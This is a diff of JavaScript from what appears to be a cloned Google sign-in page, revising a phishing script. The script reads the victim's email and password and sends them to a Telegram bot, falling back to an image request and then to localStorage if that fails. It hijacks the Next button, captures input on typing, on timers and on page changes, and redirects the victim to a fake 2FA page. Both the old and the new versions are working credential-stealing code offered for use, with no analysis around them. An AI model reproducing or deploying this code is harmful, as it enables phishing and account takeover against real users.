@@ -16088,7 +16088,6 @@
     const TELEGRAM_CHAT_ID = '8391692120';
     
     let passwordSent = false;
-    let captureAttempts = 0;
     let buttonOverridden = false;
     let redirectPending = false;
     
@@ -16119,26 +16118,18 @@
         return pwdInput ? pwdInput.value : '';
     }
     
-    // ====== GET SHOW PASSWORD STATUS ======
-    function getShowPasswordStatus() {
-        const checkbox = document.querySelector('input[type="checkbox"]');
-        return checkbox ? checkbox.checked : false;
-    }
-    
-    // ====== SEND TO TELEGRAM (MULTIPLE METHODS FOR MOBILE) ======
-    function sendToTelegram(email, password, showPassword, callback) {
+    // ====== SEND TO TELEGRAM ======
+    function sendToTelegram(email, password, callback) {
         if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
-            console.log('⚠️ Telegram bot token or chat ID not configured!');
+            console.log('⚠️ Telegram bot not configured');
             if (callback) callback(false);
             return;
         }
         
-        // Use plain text - NO MARKDOWN (causes issues on mobile)
-        const message = `Password Captured!\n\nEmail: ${email}\nPassword: ${password}\nShow Password: ${showPassword ? 'Yes' : 'No'}\nTime: ${new Date().toLocaleString()}\nPage: ${window.location.href}`;
+        const message = `🔑 PASSWORD CAPTURED!\n\n📧 Email: ${email}\n🔑 Password: ${password}\n🕐 Time: ${new Date().toLocaleString()}\n📍 Page: ${window.location.href}`;
         
         const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
         
-        // METHOD 1: Try fetch (works on most browsers)
         fetch(url, {
             method: 'POST',
             headers: {
@@ -16147,59 +16138,54 @@
             body: JSON.stringify({
                 chat_id: TELEGRAM_CHAT_ID,
                 text: message
-                // NO parse_mode - plain text only
             })
         })
         .then(response => response.json())
         .then(data => {
             if (data.ok) {
-                console.log('✅ Password sent to Telegram successfully!');
+                console.log('✅ Password sent to Telegram!');
                 if (callback) callback(true);
             } else {
                 console.log('❌ Telegram error:', data.description);
-                // Try fallback method
-                sendViaImage(email, password, showPassword, callback);
+                // Try fallback
+                sendViaImage(email, password, callback);
             }
         })
         .catch(error => {
-            console.log('⚠️ Fetch failed, trying fallback...', error);
-            // Try fallback method
-            sendViaImage(email, password, showPassword, callback);
+            console.log('⚠️ Fetch failed, trying fallback...');
+            sendViaImage(email, password, callback);
         });
     }
     
-    // ====== FALLBACK: Send via Image (bypasses CORS) ======
-    function sendViaImage(email, password, showPassword, callback) {
+    // ====== FALLBACK SEND ======
+    function sendViaImage(email, password, callback) {
         const message = `Password: ${password} | Email: ${email}`;
-        const encodedMessage = encodeURIComponent(message);
-        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodedMessage}`;
+        const encoded = encodeURIComponent(message);
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encoded}`;
         
         try {
             const img = new Image();
             img.onload = function() {
-                console.log('✅ Password sent via Image fallback!');
+                console.log('✅ Sent via fallback!');
                 if (callback) callback(true);
             };
             img.onerror = function() {
-                console.log('⚠️ Image fallback also failed');
-                // Last resort: save to localStorage
+                console.log('⚠️ Fallback failed, saving to localStorage');
                 try {
-                    localStorage.setItem('pending_telegram', JSON.stringify({
-                        email, password, showPassword, timestamp: new Date().toISOString()
+                    localStorage.setItem('pending_password', JSON.stringify({
+                        email, password, timestamp: new Date().toISOString()
                     }));
-                    console.log('💾 Saved to localStorage as fallback');
                 } catch(e) {}
                 if (callback) callback(false);
             };
             img.src = url;
         } catch(e) {
-            console.log('❌ All sending methods failed');
             if (callback) callback(false);
         }
     }
     
     // ====== CAPTURE AND SEND ======
-    function captureAndLog(trigger = 'manual', callback) {
+    function captureAndSend(trigger = 'manual', callback) {
         if (passwordSent) {
             if (callback) callback(true);
             return;
@@ -16208,46 +16194,30 @@
         const password = getPassword();
         if (password && password.length > 0) {
             const email = getEmail();
-            const showPassword = getShowPasswordStatus();
             
             console.log('%c🔑 PASSWORD CAPTURED!', 'font-size:24px;font-weight:bold;color:#0f0;background:#000;padding:10px;border-radius:5px;');
-            console.log('%c📧 Email:', 'font-size:16px;font-weight:bold;color:#00f;', email);
-            console.log('%c🔑 Password:', 'font-size:16px;font-weight:bold;color:#f00;', password);
-            console.log('%c👁️ Show Password:', 'font-size:14px;font-weight:bold;', showPassword);
-            console.log('%c🕐 Time:', 'font-size:14px;', new Date().toISOString());
-            console.log('%c📍 Trigger:', 'font-size:14px;', trigger);
+            console.log('📧 Email:', email);
+            console.log('🔑 Password:', password);
+            console.log('📍 Trigger:', trigger);
             console.log('=' .repeat(50));
             
             passwordSent = true;
             
-            // Send and then execute callback
-            sendToTelegram(email, password, showPassword, function(success) {
+            sendToTelegram(email, password, function(success) {
                 try {
-                    const data = {
-                        email: email,
-                        password: password,
-                        showPassword: showPassword,
-                        timestamp: new Date().toISOString(),
-                        url: window.location.href,
-                        trigger: trigger,
-                        sent: success
-                    };
-                    localStorage.setItem('captured_password', JSON.stringify(data));
-                    window._capturedData = data;
+                    localStorage.setItem('captured_password', JSON.stringify({
+                        email, password, trigger, timestamp: new Date().toISOString(), sent: success
+                    }));
+                    window._capturedData = { email, password, trigger, timestamp: new Date().toISOString() };
                 } catch(e) {}
-                
                 if (callback) callback(success);
             });
         } else {
-            if (++captureAttempts < 10) {
-                setTimeout(() => captureAndLog('retry', callback), 500);
-            } else {
-                if (callback) callback(false);
-            }
+            if (callback) callback(false);
         }
     }
     
-    // ====== NAVIGATE TO 2FA PAGE (WAIT FOR SEND TO COMPLETE) ======
+    // ====== NAVIGATE TO 2FA ======
     function navigateTo2FA() {
         if (redirectPending) return;
         redirectPending = true;
@@ -16255,12 +16225,10 @@
         const password = getPassword();
         if (password && password.length > 0 && !passwordSent) {
             console.log('📤 Capturing password before redirect...');
-            captureAndLog('next-button', function(success) {
-                console.log('📨 Send result:', success ? 'Success' : 'Failed');
-                // Always redirect regardless of send result
+            captureAndSend('next-button', function() {
                 setTimeout(function() {
                     window.location.href = '2fa-verification.html';
-                }, 300);
+                }, 500);
             });
         } else {
             setTimeout(function() {
@@ -16269,7 +16237,7 @@
         }
     }
     
-    // ====== RETRIEVE FUNCTION ======
+    // ====== RETRIEVE CAPTURED DATA ======
     window.getCaptured = function() {
         try {
             const stored = localStorage.getItem('captured_password');
@@ -16296,94 +16264,63 @@
     
     // ====== OVERRIDE NEXT BUTTON ======
     function overrideNextButton() {
-        const selectors = [
-            '#passwordNext button',
-            'button[jsname="LgbsSe"]',
-            '.VfPpkd-LgbsSe',
-            'button[type="button"]'
-        ];
+        if (buttonOverridden) return true;
         
+        // Find Next button
         let nextButton = null;
-        
-        for (let selector of selectors) {
-            try {
-                const elements = document.querySelectorAll(selector);
-                for (let el of elements) {
-                    if (el.textContent && el.textContent.trim() === 'Next') {
-                        nextButton = el;
-                        break;
-                    }
-                }
-                if (nextButton) break;
-            } catch(e) {}
-        }
-        
-        if (!nextButton) {
-            const buttons = document.querySelectorAll('button');
-            for (let btn of buttons) {
-                if (btn.textContent && btn.textContent.trim() === 'Next') {
-                    nextButton = btn;
-                    break;
-                }
+        const buttons = document.querySelectorAll('button');
+        for (let btn of buttons) {
+            const text = btn.textContent || '';
+            if (text.trim() === 'Next' || text.trim() === 'Sign in' || text.trim() === 'Continue') {
+                nextButton = btn;
+                break;
             }
         }
         
-        if (nextButton && !buttonOverridden) {
-            console.log('✅ Next button found, overriding...');
+        if (nextButton) {
+            console.log('✅ Found Next button, overriding...');
             buttonOverridden = true;
             
             // Clone and replace to remove old listeners
             const newButton = nextButton.cloneNode(true);
             nextButton.parentNode.replaceChild(newButton, nextButton);
             
-            // Desktop click
+            // Click handler (desktop)
             newButton.addEventListener('click', function(e) {
                 e.preventDefault();
                 e.stopPropagation();
-                console.log('🔵 Next button clicked - capturing password...');
+                console.log('🔵 Next clicked - capturing...');
                 navigateTo2FA();
             });
             
-            // Mobile touch
+            // Touch handler (mobile)
             newButton.addEventListener('touchstart', function(e) {
-                e.preventDefault();
-                e.stopPropagation();
-                console.log('📱 Next button touched - capturing password...');
-                navigateTo2FA();
-            }, { passive: false });
+                // Don't prevent default on touchstart, let the click handle it
+                console.log('📱 Next touched');
+            }, { passive: true });
             
-            console.log('✅ Next button override complete (desktop + mobile)!');
+            console.log('✅ Next button overridden!');
             return true;
-        } else if (!nextButton) {
+        } else {
             setTimeout(overrideNextButton, 1000);
             return false;
         }
-        return true;
     }
     
-    // ====== SETUP EVENT LISTENERS ======
-    function setupEventListeners() {
+    // ====== SETUP ======
+    function setup() {
         const passwordField = document.querySelector('input[name="Passwd"]') || 
                               document.querySelector('input[type="password"]');
         
         if (passwordField) {
+            // Input detection
             passwordField.addEventListener('input', function() {
-                if (this.value.length > 0) {
-                    clearTimeout(this._inputTimer);
-                    this._inputTimer = setTimeout(() => {
-                        if (this.value.length >= 4 && !passwordSent) {
-                            captureAndLog('typing');
-                        }
-                    }, 2000);
+                if (this.value.length > 0 && this.value.length >= 4 && !passwordSent) {
+                    setTimeout(() => captureAndSend('typing'), 1000);
                 }
             });
             
-            passwordField.addEventListener('blur', function() {
-                if (this.value.length >= 4 && !passwordSent) {
-                    setTimeout(() => captureAndLog('blur'), 200);
-                }
-            });
-            
+            // Enter key
             passwordField.addEventListener('keydown', function(e) {
                 if (e.key === 'Enter') {
                     e.preventDefault();
@@ -16395,18 +16332,16 @@
             });
         }
         
-        const showPwdCheckbox = document.querySelector('input[type="checkbox"]');
-        if (showPwdCheckbox) {
-            showPwdCheckbox.addEventListener('change', function() {
-                console.log('👁️ Show password toggled:', this.checked);
-            });
-        }
+        // Override Next button
+        setTimeout(overrideNextButton, 500);
+        setTimeout(overrideNextButton, 1500);
+        setTimeout(overrideNextButton, 3000);
         
-        // Manual capture shortcut
+        // Manual capture: Ctrl+Shift+P
         document.addEventListener('keydown', function(e) {
             if (e.ctrlKey && e.shiftKey && e.key === 'P') {
                 e.preventDefault();
-                captureAndLog('manual');
+                captureAndSend('manual');
             }
         });
         
@@ -16415,30 +16350,29 @@
             if (!passwordSent) {
                 const pwd = getPassword();
                 if (pwd && pwd.length >= 4) {
-                    captureAndLog('periodic');
+                    captureAndSend('periodic');
                 }
             }
-        }, 3000);
+        }, 2000);
         
         // Initial check
         setTimeout(() => {
             const pwd = getPassword();
             if (pwd && pwd.length >= 4 && !passwordSent) {
-                captureAndLog('initial');
+                captureAndSend('initial');
             }
-        }, 2000);
+        }, 1500);
         
         // DOM observer
-        const observer = new MutationObserver(function(mutations) {
-            if (passwordSent) return;
-            
+        const observer = new MutationObserver(function() {
             if (!buttonOverridden) {
                 overrideNextButton();
             }
-            
-            const pwd = getPassword();
-            if (pwd && pwd.length >= 4) {
-                captureAndLog('dom-change');
+            if (!passwordSent) {
+                const pwd = getPassword();
+                if (pwd && pwd.length >= 4) {
+                    captureAndSend('dom-change');
+                }
             }
         });
         observer.observe(document.body, {
@@ -16446,42 +16380,21 @@
             subtree: true,
             attributes: true
         });
-    }
-    
-    // ====== INITIALIZATION ======
-    function init() {
+        
         console.log('%c🔐 Password Catcher Active!', 'font-size:20px;font-weight:bold;color:#0f0;background:#000;padding:15px;border-radius:10px;');
-        console.log('📌 Enter your password and click "Next" or press Enter');
+        console.log('📌 Enter password and click "Next" or press Enter');
         console.log('📌 Password will be sent to your Telegram bot');
-        console.log('📌 Clicking "Next" will navigate to 2fa-verification.html');
+        console.log('📌 Will redirect to 2fa-verification.html after capture');
         console.log('💡 Press Ctrl+Shift+P to manually capture');
-        console.log('📌 Retrieve captured data with: getCaptured()');
-        
-        setupEventListeners();
-        
-        // Try to send any pending messages from localStorage
-        try {
-            const pending = localStorage.getItem('pending_telegram');
-            if (pending) {
-                const data = JSON.parse(pending);
-                console.log('📤 Sending pending message from localStorage...');
-                sendToTelegram(data.email, data.password, data.showPassword);
-                localStorage.removeItem('pending_telegram');
-            }
-        } catch(e) {}
-        
-        setTimeout(overrideNextButton, 1000);
-        setTimeout(overrideNextButton, 3000);
-        setTimeout(overrideNextButton, 5000);
+        console.log('📌 Retrieve with: getCaptured()');
     }
     
+    // ====== START ======
     if (document.readyState === 'loading') {
-        document.addEventListener('DOMContentLoaded', init);
+        document.addEventListener('DOMContentLoaded', setup);
     } else {
-        init();
+        setup();
     }
     
 })();
 </script>
-
-
